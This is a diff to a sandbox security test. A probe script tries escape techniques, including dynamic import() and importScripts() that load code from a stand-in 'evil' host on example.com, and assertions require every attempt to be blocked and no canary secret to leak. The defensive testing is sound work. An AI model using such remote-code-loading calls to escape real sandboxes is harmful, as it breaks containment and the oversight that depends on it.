@@ -167,10 +167,15 @@ async def probe():
     except Exception:
         results.append("bc_open=BLOCKED")
     try:
-        js.eval("import('https://example.com/evil.mjs')")
+        await js.eval("import('https://example.com/evil.mjs')")
         results.append("dyn_import=ALLOWED")
     except Exception:
         results.append("dyn_import=BLOCKED")
+    try:
+        js.eval("importScripts('https://example.com/evil.js')")
+        results.append("import_scripts=ALLOWED")
+    except Exception:
+        results.append("import_scripts=BLOCKED")
     print("\\n".join(results))
 
 await probe()
@@ -192,6 +197,8 @@ await probe()
   assert.ok(resProbe.stdout.includes('redefine_fetch=BLOCKED'), `fetch must not be overridable: ${resProbe.stdout}`);
   assert.ok(resProbe.stdout.includes('unrestricted_fetch=BLOCKED'), `unrestricted fetch must be blocked: ${resProbe.stdout}`);
   assert.ok(resProbe.stdout.includes('bc_open=BLOCKED'), `BroadcastChannel must be blocked: ${resProbe.stdout}`);
+  assert.ok(resProbe.stdout.includes('dyn_import=BLOCKED'), `dynamic import to unpinned host must be blocked: ${resProbe.stdout}`);
+  assert.ok(resProbe.stdout.includes('import_scripts=BLOCKED'), `importScripts to unpinned host must be blocked: ${resProbe.stdout}`);
 
   for (const canary of CANARIES) {
     assert.ok(!resProbe.stdout.includes(canary) && !resProbe.stderr.includes(canary), `Canary leaked: ${canary}`);
